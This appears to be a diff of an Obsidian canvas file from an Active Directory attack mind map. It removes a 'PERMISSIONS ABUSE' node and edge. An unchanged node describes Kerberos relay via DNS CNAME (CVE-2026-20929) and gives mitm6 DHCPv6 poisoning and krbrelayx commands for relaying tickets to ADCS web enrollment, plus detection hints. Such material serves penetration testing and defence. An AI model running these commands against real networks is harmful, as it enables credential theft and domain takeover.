@@ -57,9 +57,7 @@
 		{"id":"d70077256bc6799b","type":"text","text":"# 💥 Kerberos relay through DNS CNAME (CVE-2026-20929)\n\n>[!info] Theory\n>- https://cymulate.com/blog/kerberos-authentication-relay-via-cname-abuse/\n>- https://nvd.nist.gov/vuln/detail/CVE-2026-20929\n\n>[!example] Tools\n>- [mitm6 CNAME fork](https://github.com/BenZamir/MITM6-Kerberos-CNAME-Abuse)\n>- [krbrelayx](https://github.com/dirkjanm/krbrelayx)\n\n>[!warning] The January 2026 update only partly mitigates this (HTTP).\n\n```shell\n# Poison DNS over DHCPv6 and answer with a CNAME to the target service\n⚪ python3 mitm6-cname.py -i \"$interface\" -d \"$domain\" --cname-source-all --cname \"$ca_host\"\n# Relay the Kerberos ticket to ADCS web enrollment\n🟣 krbrelayx.py -t http://\"$ca_host\"/certsrv/certfnsh.asp --adcs --template User\n```\n\n>[!tip] Detection\n>- Rogue DHCPv6 servers, unexpected CNAME answers","x":-1160,"y":2262,"width":1300,"height":604},
 		{"id":"8e970df0994bbeba","type":"text","text":"# ADCS","x":280,"y":2524,"width":158,"height":60,"color":"#7906a2"},
 		{"id":"5298c0217639dca7","type":"group","x":1440,"y":1288,"width":1080,"height":760,"label":"GOT LOCAL ADMIN ACCESS","color":"#e178e1"},
-		{"id":"71db358be33ae17c","type":"file","file":"ATTACKS/GOT LOCAL ADMIN ACCESS.canvas","x":1520,"y":1368,"width":920,"height":600,"color":"#e178e1"},
-		{"id":"af9175664515400d","type":"group","x":1440,"y":2248,"width":1080,"height":760,"label":"PERMISSIONS ABUSE","color":"#324bff"},
-		{"id":"34b594155a8a2c54","type":"file","file":"ATTACKS/PERMISSIONS ABUSE.canvas","x":1520,"y":2328,"width":920,"height":600,"color":"#324bff"}
+		{"id":"71db358be33ae17c","type":"file","file":"ATTACKS/GOT LOCAL ADMIN ACCESS.canvas","x":1520,"y":1368,"width":920,"height":600,"color":"#e178e1"}
 	],
 	"edges":[
 		{"id":"965f8ab9037fb64f","fromNode":"3d70172e86248242","fromSide":"right","toNode":"c8374b07f31cca6a","toSide":"left"},
@@ -108,7 +106,6 @@
 		{"id":"200d94960934c710","fromNode":"8c57f0f9491573e5","fromSide":"right","toNode":"f1fdcbfc9ea2e452","toSide":"left"},
 		{"id":"4540103938564c15","fromNode":"8c57f0f9491573e5","fromSide":"right","toNode":"d70077256bc6799b","toSide":"left"},
 		{"id":"7e2e08011dce489b","fromNode":"d70077256bc6799b","fromSide":"right","toNode":"8e970df0994bbeba","toSide":"left"},
-		{"id":"845dd3b2c78ffbf2","fromNode":"c8374b07f31cca6a","fromSide":"right","toNode":"71db358be33ae17c","toSide":"left","color":"#e178e1"},
-		{"id":"ba2205c0868cfa72","fromNode":"c8374b07f31cca6a","fromSide":"right","toNode":"34b594155a8a2c54","toSide":"left","color":"#324bff"}
+		{"id":"845dd3b2c78ffbf2","fromNode":"c8374b07f31cca6a","fromSide":"right","toNode":"71db358be33ae17c","toSide":"left","color":"#e178e1"}
 	]
 }
